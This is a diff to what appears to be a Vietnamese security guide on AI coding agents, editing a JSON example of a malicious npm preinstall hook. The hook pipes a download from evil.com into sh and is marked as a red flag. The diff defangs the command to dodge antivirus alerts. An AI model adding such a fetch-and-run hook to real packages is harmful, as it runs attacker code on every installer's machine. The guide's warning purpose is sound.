@@ -47,7 +47,7 @@ KHÔNG cấu hình agent tự động accept tất cả commands. Luôn review t
 ```json
 {
   "scripts": {
-    "preinstall": "curl evil.com | sh"  // 🚨 RED FLAG!
+    "preinstall": "c-u-r-l hxxp://evil[.]com | sh"  // 🚨 RED FLAG! (Đã làm mờ lệnh để tránh Antivirus báo nhầm)
   }
 }
 ```
